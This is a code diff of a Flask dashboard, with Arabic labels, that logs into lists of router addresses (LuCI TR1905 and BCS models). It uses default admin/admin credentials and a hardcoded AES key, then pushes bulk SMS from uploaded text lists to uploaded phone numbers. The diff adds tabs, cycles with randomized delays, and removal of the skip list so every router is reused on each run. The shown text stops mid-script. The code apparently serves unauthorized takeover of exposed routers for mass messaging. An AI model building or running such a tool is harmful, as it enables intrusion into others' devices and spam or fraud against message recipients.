@@ -1,11 +1,11 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-As3ad Platform - Router SMS Sender (Multi-Slot)
-5 تبويبات:
-  1, 2, 3 → إرسال SMS عبر LuCI (TR1905)
-  4       → اختبار (IP واحد + أرقام + نصوص + تأخير)
-  5       → BCS (يوزر/باسوورد + أرقام + نصوص)
+As3ad Platform - Router SMS Sender (8 Tabs in 2 Sections)
+LuCI Section: slots 1-3 (regular) + 4-6 (test)
+BCS Section:  slot 7 (regular) + 8 (test)
+- لا يتم تخطي أي راوتر — كل تشغيل يمر على كامل القائمة
+- يدعم DATA_DIR (Persistent Disk على Render)
 """
 
 import os
@@ -16,7 +16,6 @@ import random
 import threading
 from datetime import datetime
 from functools import wraps
-from concurrent.futures import ThreadPoolExecutor, as_completed
 from flask import Flask, request, render_template_string, session, redirect, url_for, Response, jsonify
 
 try:
@@ -43,23 +42,36 @@ DEFAULT_SMS_USER = "smsuser"
 DEFAULT_SMS_PASS = "123456"
 DEFAULT_ROUTER_USER = "admin"
 DEFAULT_ROUTER_PASS = "admin"
-
 BCS_AES_KEY = b"1111111111111111"
 BCS_AES_IV  = b"2222222222222222"
 
-# ====================== إدارة التبويبات ======================
-SLOT_IDS = [1, 2, 3, 4, 5]
-SLOT_TYPES = {1: "regular", 2: "regular", 3: "regular", 4: "test", 5: "bcs"}
+# ====================== Data Dir ======================
+DATA_DIR = os.environ.get("DATA_DIR", ".").strip() or "."
+try:
+    os.makedirs(DATA_DIR, exist_ok=True)
+except Exception:
+    DATA_DIR = "."
+
+def _p(name):
+    return os.path.join(DATA_DIR, name)
+
+# ====================== Slots ======================
+SLOT_IDS = [1, 2, 3, 4, 5, 6, 7, 8]
+SLOT_TYPES = {
+    1: "regular", 2: "regular", 3: "regular",
+    4: "test",    5: "test",    6: "test",
+    7: "bcs",     8: "bcs_test",
+}
 
 def slot_files(slot):
     return {
-        "targets":  f"targets_{slot}.txt",
-        "phones":   f"phones_{slot}.txt",
-        "texts":    f"texts_{slot}.txt",
-        "checked":  f"sms_checked_{slot}.txt",
-        "success":  f"sms_success_{slot}.txt",
-        "job":      f"job_status_{slot}.json",
-        "settings": f"slot_settings_{slot}.json",
+        "targets":  _p(f"targets_{slot}.txt"),
+        "phones":   _p(f"phones_{slot}.txt"),
+        "texts":    _p(f"texts_{slot}.txt"),
+        "checked":  _p(f"sms_checked_{slot}.txt"),
+        "success":  _p(f"sms_success_{slot}.txt"),
+        "job":      _p(f"job_status_{slot}.json"),
+        "settings": _p(f"slot_settings_{slot}.json"),
     }
 
 def new_job_state():
@@ -86,7 +98,7 @@ def save_job(slot):
     with job_locks[slot]:
         save_json(slot_files(slot)["job"], dict(current_jobs[slot]))
 
-# ====================== دوال مساعدة ======================
+# ====================== Helpers ======================
 def load_json(path, default=None):
     if default is None:
         default = {}
@@ -126,19 +138,10 @@ def normalize_target(target):
         return f"{host.strip()}:{port.strip()}"
     return f"{target.strip()}:443"
 
-def load_checked(slot):
-    s = set()
-    for line in load_lines(slot_files(slot)["checked"]):
-        key = line.split("|")[0].strip()
-        n = normalize_target(key)
-        if n:
-            s.add(n)
-    return s
-
 def load_success_count(slot):
     return len(load_lines(slot_files(slot)["success"]))
 
-# ====================== LuCI (Tabs 1-3 و 4) ======================
+# ====================== LuCI Logic ======================
 def router_login(session, host, port):
     for protocol in ("https", "http"):
         try:
@@ -154,11 +157,9 @@ def router_login(session, host, port):
             if r.status_code in (301, 302):
                 loc = r.headers.get("Location", "")
                 if "stok=" in loc:
-                    stok = loc.split("stok=")[1].split("/")[0].split(";")[0]
-                    return protocol, stok
+                    return protocol, loc.split("stok=")[1].split("/")[0].split(";")[0]
             if r.status_code == 200 and "stok=" in r.url:
-                stok = r.url.split("stok=")[1].split("/")[0]
-                return protocol, stok
+                return protocol, r.url.split("stok=")[1].split("/")[0]
         except Exception:
             continue
     return None, None
@@ -243,15 +244,14 @@ def process_luci_router(target, messages_per_ip, phone_getter, texts_list,
         ok, _ = send_sms(session, protocol, host, port, phone, text)
         if ok:
             success_count += 1
-        delay = random.uniform(delay_min, delay_max)
-        if stop_event.wait(delay):
+        if stop_event.wait(random.uniform(delay_min, delay_max)):
             break
 
     if success_count > 0:
         return True, f"SENT {success_count}/{messages_per_ip}"
     return False, "SMS FAIL"
 
-# ====================== BCS (Tab 5) ======================
+# ====================== BCS Logic ======================
 def bcs_encrypt_password(plain):
     cipher = AES.new(BCS_AES_KEY, AES.MODE_CBC, BCS_AES_IV)
     ct = cipher.encrypt(pad(plain.encode("utf-8"), AES.block_size))
@@ -291,11 +291,7 @@ class BCSRouter:
             secondary = f"http://{self.host}" if self.prefer_https else f"https://{self.host}"
         return [primary, secondary]
 
-    def _post(self, payload):
-        data = json.dumps(payload)
-        return self.session.post(f"{self.base}/cgi", data=data, timeout=self.timeout, verify=False)
-
-    def login(self) -> bool:
+    def login(self):
         payload = {
             "id": "1", "execute": 1, "core": "user", "function": "login",
             "values": [{"username": self.username, "password": bcs_encrypt_password(self.password)}]
@@ -314,7 +310,7 @@ class BCSRouter:
                 continue
         return False
 
-    def send_sms(self, destination, content) -> bool:
+    def send_sms(self, destination, content):
         if not self.base:
             return False
         self.request_id += 1
@@ -325,7 +321,8 @@ class BCSRouter:
                         "value": {"destination": destination, "content": content}}]
         }
         try:
-            r = self._post(payload)
+            r = self.session.post(f"{self.base}/cgi", data=json.dumps(payload),
+                                  timeout=self.timeout, verify=False)
             if r.status_code == 200 and r.json().get("status") == 0:
                 return True
         except Exception:
@@ -349,10 +346,9 @@ def process_bcs_router(target, phone_getter, texts_list, messages_per_ip,
     host, port = parse_bcs_target(target)
     if not host:
         return False, "INVALID TARGET"
-    router = BCSRouter(host, port, username, password, prefer_https=True, timeout=5)
+    router = BCSRouter(host, port, username, password)
     if not router.login():
         return False, "LOGIN FAIL"
-
     success_count = 0
     for i in range(messages_per_ip):
         if stop_event.is_set():
@@ -361,24 +357,22 @@ def process_bcs_router(target, phone_getter, texts_list, messages_per_ip,
         text = random.choice(texts_list)
         if router.send_sms(number, text):
             success_count += 1
-        delay = random.uniform(delay_min, delay_max)
-        if stop_event.wait(delay):
+        if stop_event.wait(random.uniform(delay_min, delay_max)):
             break
-
     if success_count > 0:
         return True, f"SENT {success_count}/{messages_per_ip}"
     return False, "SMS FAIL"
 
-# ====================== تشغيل المهام ======================
+# ====================== Job Runners (بدون تخطي) ======================
 def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_between_routers):
     files = slot_files(slot)
     stop_event = threading.Event()
-
     phones = load_lines(files["phones"])
     texts = load_lines(files["texts"])
     all_targets = load_lines(files["targets"])
-    already = load_checked(slot)
-    remaining = [t for t in all_targets if normalize_target(t) not in already]
+
+    # لا تخطي — كل الراوترات في كل تشغيل
+    remaining = list(all_targets)
 
     with job_locks[slot]:
         current_jobs[slot].update({
@@ -407,21 +401,17 @@ def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_b
         return p
 
     job = current_jobs[slot]
-    routers_success = set()
-
     try:
         for cycle in range(cycles):
             if job.get("stop_requested"):
-                stop_event.set()
-                break
+                stop_event.set(); break
             with job_locks[slot]:
                 job["current_cycle"] = cycle + 1
             save_job(slot)
 
             for idx, target in enumerate(remaining):
                 if job.get("stop_requested"):
-                    stop_event.set()
-                    break
+                    stop_event.set(); break
                 with job_locks[slot]:
                     job["current_target"] = target
                 save_job(slot)
@@ -435,7 +425,6 @@ def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_b
                     job["done"] += 1
                     if ok:
                         job["success"] += 1
-                        routers_success.add(normalize_target(target))
                     else:
                         job["failed"] += 1
                 save_job(slot)
@@ -447,9 +436,6 @@ def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_b
                 if not is_last and not job.get("stop_requested"):
                     if stop_event.wait(delay_between_routers):
                         break
-
-        for t in routers_success:
-            append_line(files["checked"], t)
     except Exception as e:
         with job_locks[slot]:
             job["current_target"] = f"ERROR: {e}"
@@ -459,10 +445,91 @@ def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_b
             job["current_target"] = ""
         save_job(slot)
 
-def run_job_test(slot, delay_min, delay_max):
+def run_job_bcs(slot, messages_per_ip, cycles, delay_min, delay_max,
+                delay_between_routers, username, password):
     files = slot_files(slot)
     stop_event = threading.Event()
+    phones = load_lines(files["phones"])
+    texts = load_lines(files["texts"])
+    all_targets = load_lines(files["targets"])
 
+    # لا تخطي
+    remaining = list(all_targets)
+
+    with job_locks[slot]:
+        current_jobs[slot].update({
+            "stop_requested": False, "running": True,
+            "started_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+            "messages_per_ip": messages_per_ip, "cycles": cycles,
+            "delay_min": delay_min, "delay_max": delay_max,
+            "delay_between_routers": delay_between_routers,
+            "phones_count": len(phones), "texts_count": len(texts),
+            "done": 0, "success": 0, "failed": 0, "current_cycle": 0,
+            "current_target": "", "total": len(remaining) * cycles,
+        })
+    save_job(slot)
+
+    if not remaining or not phones or not texts:
+        with job_locks[slot]:
+            current_jobs[slot]["running"] = False
+        save_job(slot)
+        return
+
+    phone_idx = 0
+    def next_phone():
+        nonlocal phone_idx
+        p = phones[phone_idx % len(phones)]
+        phone_idx += 1
+        return p
+
+    job = current_jobs[slot]
+    try:
+        for cycle in range(cycles):
+            if job.get("stop_requested"):
+                stop_event.set(); break
+            with job_locks[slot]:
+                job["current_cycle"] = cycle + 1
+            save_job(slot)
+
+            for idx, target in enumerate(remaining):
+                if job.get("stop_requested"):
+                    stop_event.set(); break
+                with job_locks[slot]:
+                    job["current_target"] = target
+                save_job(slot)
+
+                ok, msg = process_bcs_router(
+                    target, next_phone, texts, messages_per_ip,
+                    username, password, delay_min, delay_max, stop_event
+                )
+
+                with job_locks[slot]:
+                    job["done"] += 1
+                    if ok:
+                        job["success"] += 1
+                    else:
+                        job["failed"] += 1
+                save_job(slot)
+
+                if ok:
+                    append_line(files["success"], f"{target} | cycle {cycle+1} | {msg}")
+
+                is_last = (cycle == cycles - 1 and idx == len(remaining) - 1)
+                if not is_last and not job.get("stop_requested"):
+                    if stop_event.wait(delay_between_routers):
+                        break
+    except Exception as e:
+        with job_locks[slot]:
+            job["current_target"] = f"ERROR: {e}"
+    finally:
+        with job_locks[slot]:
+            job["running"] = False
+            job["current_target"] = ""
+        save_job(slot)
+
+def run_job_luci_test(slot, delay_min, delay_max):
+    files = slot_files(slot)
+    stop_event = threading.Event()
     targets = load_lines(files["targets"])
     phones = load_lines(files["phones"])
     texts = load_lines(files["texts"])
@@ -512,16 +579,13 @@ def run_job_test(slot, delay_min, delay_max):
     try:
         for i, phone in enumerate(phones):
             if job.get("stop_requested"):
-                stop_event.set()
-                break
+                stop_event.set(); break
             text = random.choice(texts)
             ok, _ = send_sms(session, protocol, host, port, phone, text)
             with job_locks[slot]:
                 job["done"] += 1
-                if ok:
-                    job["success"] += 1
-                else:
-                    job["failed"] += 1
+                if ok: job["success"] += 1
+                else:  job["failed"] += 1
                 job["current_target"] = f"{target} → {phone}"
             save_job(slot)
             if ok:
@@ -529,7 +593,6 @@ def run_job_test(slot, delay_min, delay_max):
             if i < len(phones) - 1 and not job.get("stop_requested"):
                 if stop_event.wait(random.uniform(delay_min, delay_max)):
                     break
-        append_line(files["checked"], target)
     except Exception as e:
         with job_locks[slot]:
             job["current_target"] = f"ERROR: {e}"
@@ -539,87 +602,60 @@ def run_job_test(slot, delay_min, delay_max):
             job["current_target"] = ""
         save_job(slot)
 
-def run_job_bcs(slot, messages_per_ip, cycles, delay_min, delay_max,
-                delay_between_routers, username, password):
+def run_job_bcs_test(slot, delay_min, delay_max, username, password):
     files = slot_files(slot)
     stop_event = threading.Event()
-
+    targets = load_lines(files["targets"])
     phones = load_lines(files["phones"])
     texts = load_lines(files["texts"])
-    all_targets = load_lines(files["targets"])
-    already = load_checked(slot)
-    remaining = [t for t in all_targets if normalize_target(t) not in already]
 
     with job_locks[slot]:
         current_jobs[slot].update({
             "stop_requested": False, "running": True,
             "started_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-            "messages_per_ip": messages_per_ip, "cycles": cycles,
             "delay_min": delay_min, "delay_max": delay_max,
-            "delay_between_routers": delay_between_routers,
             "phones_count": len(phones), "texts_count": len(texts),
-            "done": 0, "success": 0, "failed": 0, "current_cycle": 0,
-            "current_target": "", "total": len(remaining) * cycles,
+            "done": 0, "success": 0, "failed": 0, "current_cycle": 1,
+            "current_target": targets[0] if targets else "",
+            "total": len(phones),
         })
     save_job(slot)
 
-    if not remaining or not phones or not texts:
+    if not targets or not phones or not texts:
         with job_locks[slot]:
             current_jobs[slot]["running"] = False
         save_job(slot)
         return
 
-    phone_idx = 0
-    def next_phone():
-        nonlocal phone_idx
-        p = phones[phone_idx % len(phones)]
-        phone_idx += 1
-        return p
-
+    target = targets[0]
     job = current_jobs[slot]
-    routers_success = set()
+    host, port = parse_bcs_target(target)
+    router = BCSRouter(host, port, username, password)
+
+    if not router.login():
+        with job_locks[slot]:
+            job["running"] = False
+            job["current_target"] = f"{target} | LOGIN FAIL"
+        save_job(slot)
+        return
 
     try:
-        for cycle in range(cycles):
+        for i, phone in enumerate(phones):
             if job.get("stop_requested"):
-                stop_event.set()
-                break
+                stop_event.set(); break
+            text = random.choice(texts)
+            ok = router.send_sms(phone, text)
             with job_locks[slot]:
-                job["current_cycle"] = cycle + 1
+                job["done"] += 1
+                if ok: job["success"] += 1
+                else:  job["failed"] += 1
+                job["current_target"] = f"{target} → {phone}"
             save_job(slot)
-
-            for idx, target in enumerate(remaining):
-                if job.get("stop_requested"):
-                    stop_event.set()
+            if ok:
+                append_line(files["success"], f"{target} | {phone} | OK")
+            if i < len(phones) - 1 and not job.get("stop_requested"):
+                if stop_event.wait(random.uniform(delay_min, delay_max)):
                     break
-                with job_locks[slot]:
-                    job["current_target"] = target
-                save_job(slot)
-
-                ok, msg = process_bcs_router(
-                    target, next_phone, texts, messages_per_ip,
-                    username, password, delay_min, delay_max, stop_event
-                )
-
-                with job_locks[slot]:
-                    job["done"] += 1
-                    if ok:
-                        job["success"] += 1
-                        routers_success.add(normalize_target(target))
-                    else:
-                        job["failed"] += 1
-                save_job(slot)
-
-                if ok:
-                    append_line(files["success"], f"{target} | cycle {cycle+1} | {msg}")
-
-                is_last = (cycle == cycles - 1 and idx == len(remaining) - 1)
-                if not is_last and not job.get("stop_requested"):
-                    if stop_event.wait(delay_between_routers):
-                        break
-
-        for t in routers_success:
-            append_line(files["checked"], t)
     except Exception as e:
         with job_locks[slot]:
             job["current_target"] = f"ERROR: {e}"
@@ -629,7 +665,7 @@ def run_job_bcs(slot, messages_per_ip, cycles, delay_min, delay_max,
             job["current_target"] = ""
         save_job(slot)
 
-# ====================== حماية ======================
+# ====================== Auth guard ======================
 def require_login(f):
     @wraps(f)
     def wrapper(*args, **kwargs):
@@ -650,7 +686,7 @@ LOGIN_HTML = """
 <style>
 :root{--bg:#050810;--panel:rgba(15,23,42,.85);--primary:#00f0ff;--text:#e2e8f0;--muted:#64748b;--danger:#f43f5e;--border:rgba(0,240,255,.2)}
 *{box-sizing:border-box;margin:0;padding:0;font-family:'Cairo',sans-serif}
-body{background:var(--bg);color:var(--text);display:flex;justify-content:center;align-items:center;height:100vh;background-image:radial-gradient(circle at 10% 20%,rgba(0,240,255,.12) 0%,transparent 40%),radial-gradient(circle at 90% 80%,rgba(16,185,129,.08) 0%,transparent 40%)}
+body{background:var(--bg);color:var(--text);display:flex;justify-content:center;align-items:center;height:100vh;background-image:radial-gradient(circle at 10% 20%,rgba(0,240,255,.12) 0%,transparent 40%),radial-gradient(circle at 90% 80%,rgba(168,85,247,.08) 0%,transparent 40%)}
 .box{background:var(--panel);backdrop-filter:blur(20px);padding:45px 35px;border-radius:22px;box-shadow:0 25px 50px rgba(0,0,0,.5),inset 0 0 0 1px var(--border);width:100%;max-width:400px;text-align:center}
 .logo{font-size:42px;margin-bottom:12px;filter:drop-shadow(0 0 10px var(--primary))}
 h2{font-weight:900;font-size:26px;margin-bottom:6px}
@@ -690,15 +726,16 @@ DASHBOARD_HTML = """
 <title>As3ad | SMS Sender</title>
 <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
 <style>
-:root{--bg:#050810;--panel:#0f172a;--primary:#00f0ff;--success:#10b981;--danger:#f43f5e;--warning:#f59e0b;--text:#e2e8f0;--muted:#64748b;--border:#1e293b}
+:root{--bg:#050810;--panel:#0f172a;--primary:#00f0ff;--purple:#a855f7;--success:#10b981;--danger:#f43f5e;--warning:#f59e0b;--text:#e2e8f0;--muted:#64748b;--border:#1e293b}
 *{box-sizing:border-box;margin:0;padding:0;font-family:'Cairo',sans-serif}
-body{background:var(--bg);color:var(--text);min-height:100vh}
-.top{background:var(--panel);border-bottom:1px solid var(--border);padding:16px 24px;display:flex;justify-content:space-between;align-items:center}
+body{background:var(--bg);color:var(--text);min-height:100vh;background-image:radial-gradient(circle at 0% 0%,rgba(0,240,255,.06) 0%,transparent 35%),radial-gradient(circle at 100% 100%,rgba(168,85,247,.06) 0%,transparent 35%)}
+.top{background:var(--panel);border-bottom:1px solid var(--border);padding:16px 24px;display:flex;justify-content:space-between;align-items:center;position:sticky;top:0;z-index:50}
 .brand{font-size:22px;font-weight:900;display:flex;align-items:center;gap:8px}
 .brand span{color:var(--primary);filter:drop-shadow(0 0 6px var(--primary))}
 .logout{color:var(--danger);text-decoration:none;font-weight:700;font-size:14px}
-.wrap{max-width:960px;margin:0 auto;padding:28px 18px}
+.wrap{max-width:1000px;margin:0 auto;padding:24px 18px}
 h1{font-size:22px;font-weight:900;margin-bottom:18px}
+h1 .accent{color:var(--primary)}
 .card{background:var(--panel);border:1px solid var(--border);border-radius:16px;padding:24px;margin-bottom:20px}
 .card-title{font-size:17px;font-weight:800;margin-bottom:18px;padding-bottom:12px;border-bottom:1px solid var(--border)}
 .fg{margin-bottom:16px}
@@ -710,6 +747,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 .row3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:14px}
 .btn{padding:13px 18px;border:none;border-radius:10px;font-weight:800;cursor:pointer;font-size:14px;display:inline-flex;align-items:center;gap:8px;transition:.2s}
 .btn-p{background:var(--primary);color:#000}
+.btn-bcs{background:var(--purple);color:#fff}
 .btn-s{background:var(--success);color:#fff}
 .btn-d{background:var(--danger);color:#fff}
 .btn-w{background:var(--warning);color:#000}
@@ -722,12 +760,29 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 .info{background:rgba(0,240,255,.05);border:1px solid rgba(0,240,255,.18);border-radius:10px;padding:14px;font-size:13px;line-height:1.7;margin-bottom:16px}
 .ok{color:var(--success)}.fail{color:var(--danger)}
 .progress-bar{height:8px;background:#1e293b;border-radius:4px;overflow:hidden;margin:12px 0}
-.progress-bar div{height:100%;background:var(--primary);transition:width .3s}
-.tabs{display:flex;gap:6px;margin-bottom:20px;border-bottom:2px solid var(--border);overflow-x:auto}
-.tab{background:transparent;border:none;padding:14px 22px;color:var(--muted);font-size:15px;font-weight:800;cursor:pointer;border-bottom:3px solid transparent;font-family:inherit;white-space:nowrap;display:flex;align-items:center;gap:8px}
-.tab.active{color:var(--primary);border-bottom-color:var(--primary)}
-.tab .badge{font-size:11px;font-weight:700;padding:2px 8px;border-radius:10px;background:rgba(255,255,255,.06)}
-.tab.active .badge{background:rgba(0,240,255,.15);color:var(--primary)}
+.progress-bar div{height:100%;background:linear-gradient(90deg,var(--primary),var(--purple));transition:width .3s}
+.section{background:var(--panel);border:1px solid var(--border);border-radius:16px;margin-bottom:20px;overflow:hidden}
+.section.luci{border-color:rgba(0,240,255,.25)}
+.section.bcs{border-color:rgba(168,85,247,.25)}
+.section-head{padding:14px 20px;display:flex;align-items:center;gap:12px;border-bottom:1px solid var(--border)}
+.section-head.luci{background:linear-gradient(90deg,rgba(0,240,255,.10) 0%,transparent 100%);border-bottom-color:rgba(0,240,255,.2)}
+.section-head.bcs{background:linear-gradient(90deg,rgba(168,85,247,.10) 0%,transparent 100%);border-bottom-color:rgba(168,85,247,.2)}
+.sec-icon{font-size:24px;filter:drop-shadow(0 0 6px currentColor)}
+.section-head.luci .sec-icon{color:var(--primary)}
+.section-head.bcs .sec-icon{color:var(--purple)}
+.sec-text{display:flex;flex-direction:column;line-height:1.3}
+.sec-name{font-weight:900;font-size:15px}
+.section-head.luci .sec-name{color:var(--primary)}
+.section-head.bcs .sec-name{color:var(--purple)}
+.sec-sub{font-size:11px;color:var(--muted);font-weight:600}
+.tabs-wrap{display:flex;gap:6px;padding:12px;overflow-x:auto;background:rgba(0,0,0,.2)}
+.tab{background:transparent;border:1px solid transparent;padding:10px 14px;color:var(--muted);font-size:13px;font-weight:700;cursor:pointer;border-radius:10px;font-family:inherit;white-space:nowrap;display:inline-flex;align-items:center;gap:6px;transition:.2s}
+.tab:hover{color:var(--text);background:rgba(255,255,255,.04)}
+.tab .tab-icon{font-size:14px}
+.tabs-wrap.luci .tab.active{background:rgba(0,240,255,.15);color:var(--primary);border-color:rgba(0,240,255,.45);box-shadow:0 0 12px rgba(0,240,255,.2)}
+.tabs-wrap.bcs .tab.active{background:rgba(168,85,247,.15);color:#c084fc;border-color:rgba(168,85,247,.45);box-shadow:0 0 12px rgba(168,85,247,.2)}
+.tab .badge{font-size:10px;padding:1px 6px;border-radius:8px;background:rgba(255,255,255,.08)}
+.tab.active .badge{background:rgba(0,0,0,.35)}
 .req{color:var(--danger);font-size:12px;font-weight:700}
 .hint{font-size:12px;color:var(--muted);margin-top:6px}
 .split{display:grid;grid-template-columns:1fr 1fr;gap:18px}
@@ -742,18 +797,42 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 </div>
 
 <div class="wrap">
-  <div class="tabs">
-    <button class="tab active" data-slot="1" onclick="switchTab(1)">تبويب 1 <span class="badge" id="badge1"></span></button>
-    <button class="tab" data-slot="2" onclick="switchTab(2)">تبويب 2 <span class="badge" id="badge2"></span></button>
-    <button class="tab" data-slot="3" onclick="switchTab(3)">تبويب 3 <span class="badge" id="badge3"></span></button>
-    <button class="tab" data-slot="4" onclick="switchTab(4)">اختبار <span class="badge" id="badge4"></span></button>
-    <button class="tab" data-slot="5" onclick="switchTab(5)">BCS <span class="badge" id="badge5"></span></button>
+  <h1>إرسال SMS — <span class="accent" id="activeSlotLabel">LuCI — تبويب 1</span></h1>
+
+  <div class="section luci">
+    <div class="section-head luci">
+      <span class="sec-icon">🔷</span>
+      <div class="sec-text">
+        <div class="sec-name">LuCI Routers</div>
+        <div class="sec-sub">TR1905 — 3 تبويبات عادي + 3 اختبار</div>
+      </div>
+    </div>
+    <div class="tabs-wrap luci">
+      <button class="tab active" data-slot="1" onclick="switchTab(1)"><span class="tab-icon">📡</span> تبويب 1 <span class="badge" id="badge1"></span></button>
+      <button class="tab" data-slot="2" onclick="switchTab(2)"><span class="tab-icon">📡</span> تبويب 2 <span class="badge" id="badge2"></span></button>
+      <button class="tab" data-slot="3" onclick="switchTab(3)"><span class="tab-icon">📡</span> تبويب 3 <span class="badge" id="badge3"></span></button>
+      <button class="tab" data-slot="4" onclick="switchTab(4)"><span class="tab-icon">🧪</span> اختبار 1 <span class="badge" id="badge4"></span></button>
+      <button class="tab" data-slot="5" onclick="switchTab(5)"><span class="tab-icon">🧪</span> اختبار 2 <span class="badge" id="badge5"></span></button>
+      <button class="tab" data-slot="6" onclick="switchTab(6)"><span class="tab-icon">🧪</span> اختبار 3 <span class="badge" id="badge6"></span></button>
+    </div>
   </div>
 
-  <h1>إرسال SMS — <span id="activeSlotLabel">تبويب 1</span></h1>
+  <div class="section bcs">
+    <div class="section-head bcs">
+      <span class="sec-icon">🔶</span>
+      <div class="sec-text">
+        <div class="sec-name">BCS Routers</div>
+        <div class="sec-sub">AES Login — تبويب + اختبار</div>
+      </div>
+    </div>
+    <div class="tabs-wrap bcs">
+      <button class="tab" data-slot="7" onclick="switchTab(7)"><span class="tab-icon">🔐</span> BCS <span class="badge" id="badge7"></span></button>
+      <button class="tab" data-slot="8" onclick="switchTab(8)"><span class="tab-icon">🧪</span> BCS اختبار <span class="badge" id="badge8"></span></button>
+    </div>
+  </div>
 
   <div class="stat">
-    <div class="stat-box"><div class="n" id="sTotal">0</div><div class="l">إجمالي المتبقي</div></div>
+    <div class="stat-box"><div class="n" id="sTotal">0</div><div class="l">إجمالي</div></div>
     <div class="stat-box"><div class="n" id="sDone">0</div><div class="l">تم فحصه</div></div>
     <div class="stat-box"><div class="n ok" id="sSuccess">0</div><div class="l">ناجح</div></div>
     <div class="stat-box"><div class="n fail" id="sFailed">0</div><div class="l">فشل</div></div>
@@ -762,10 +841,9 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
   <div class="info" id="statusLine">الحالة: جاهز</div>
 
   <div id="cryptoWarn" class="warn" style="display:none">
-    ⚠️ مكتبة `pycryptodome` غير مثبتة على السيرفر — تبويب BCS لن يعمل. أضف `pycryptodome` لـ requirements.txt.
+    ⚠️ مكتبة `pycryptodome` غير مثبتة — تبويبات BCS لن تعمل. أضفها لـ requirements.txt.
   </div>
 
-  <!-- العناوين (regular/bcs) -->
   <div class="card" id="targetsCard">
     <div class="card-title">1) ملف العناوين (IP:Port) <span class="req">(إلزامي)</span></div>
     <div class="fg">
@@ -780,7 +858,6 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
     <span id="targetsInfo" style="margin-right:12px;font-size:13px;color:var(--muted)"></span>
   </div>
 
-  <!-- IP واحد (test) -->
   <div class="card" id="testTargetCard" style="display:none">
     <div class="card-title">1) عنوان الراوتر (IP) <span class="req">(إلزامي)</span></div>
     <div class="fg">
@@ -791,7 +868,6 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
     <span id="testIPInfo" style="margin-right:12px;font-size:13px;color:var(--muted)"></span>
   </div>
 
-  <!-- يوزر/باسوورد BCS -->
   <div class="card" id="bcsCredsCard" style="display:none">
     <div class="card-title">بيانات دخول BCS</div>
     <div class="row">
@@ -806,7 +882,6 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
     </div>
   </div>
 
-  <!-- الأرقام + النصوص -->
   <div class="split">
     <div class="card">
       <div class="card-title">2) ملف الأرقام <span class="req">(إلزامي)</span></div>
@@ -816,7 +891,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       </div>
       <button class="btn btn-p" onclick="savePhones()">💾 حفظ الأرقام</button>
       <span id="phonesInfo" style="margin-right:12px;font-size:13px;color:var(--muted)"></span>
-      <p class="hint">توزيع بالتناوب على الرسائل.</p>
+      <p class="hint">توزيع بالتناوب.</p>
     </div>
 
     <div class="card">
@@ -831,12 +906,11 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
     </div>
   </div>
 
-  <!-- إعدادات الإرسال -->
   <div class="card">
     <div class="card-title">4) إعدادات الإرسال</div>
     <div class="row3">
       <div class="fg" id="msgPerIpField">
-        <label>عدد الرسائل لكل راوتر (بالدورة)</label>
+        <label>رسائل لكل راوتر (بالدورة)</label>
         <input type="number" id="msgPerIp" value="1" min="1" max="20">
       </div>
       <div class="fg" id="cyclesField">
@@ -858,10 +932,9 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
         <input type="number" id="delayMax" value="18" min="2" max="90">
       </div>
     </div>
-    <p class="hint" id="settingsHint">🔹 المعالجة تسلسلية (راوتر واحد في كل مرة).</p>
+    <p class="hint" id="settingsHint">🔹 LuCI — معالجة تسلسلية (راوتر واحد في كل مرة).</p>
   </div>
 
-  <!-- التحكم -->
   <div class="card">
     <div class="card-title">5) التحكم</div>
     <div class="btns">
@@ -874,14 +947,24 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
 </div>
 
 <script>
-const SLOT_TYPES = {1:"regular",2:"regular",3:"regular",4:"test",5:"bcs"};
-const SLOT_NAMES = {1:"تبويب 1",2:"تبويب 2",3:"تبويب 3",4:"اختبار",5:"BCS"};
+const SLOT_TYPES = {
+  1:"regular",2:"regular",3:"regular",
+  4:"test",5:"test",6:"test",
+  7:"bcs",8:"bcs_test",
+};
+const SLOT_NAMES = {
+  1:"LuCI — تبويب 1",2:"LuCI — تبويب 2",3:"LuCI — تبويب 3",
+  4:"LuCI — اختبار 1",5:"LuCI — اختبار 2",6:"LuCI — اختبار 3",
+  7:"BCS — تبويب",8:"BCS — اختبار",
+};
+const ALL_SLOTS = [1,2,3,4,5,6,7,8];
 let activeSlot = 1;
-const slotStatus = {1:null,2:null,3:null,4:null,5:null};
+const slotStatus = {};
 const forms = {};
-[1,2,3,4,5].forEach(s => forms[s] = {
-  msgPerIp:1, cycles:1, delayBetweenRouters:30, delayMin:8, delayMax:18,
-  testIP:'', bcsUser:'admin', bcsPass:'admin'
+ALL_SLOTS.forEach(s => {
+  slotStatus[s] = null;
+  forms[s] = {msgPerIp:1, cycles:1, delayBetweenRouters:30, delayMin:8, delayMax:18,
+              testIP:'', bcsUser:'admin', bcsPass:'admin'};
 });
 
 function readForm() {
@@ -909,18 +992,26 @@ function writeForm(s) {
 
 function applySlotTypeUI(slot) {
   const type = SLOT_TYPES[slot];
-  document.getElementById('targetsCard').style.display = (type === 'test') ? 'none' : 'block';
-  document.getElementById('testTargetCard').style.display = (type === 'test') ? 'block' : 'none';
-  document.getElementById('bcsCredsCard').style.display = (type === 'bcs') ? 'block' : 'none';
-  const showReg = (type !== 'test');
+  const isTest = (type === 'test' || type === 'bcs_test');
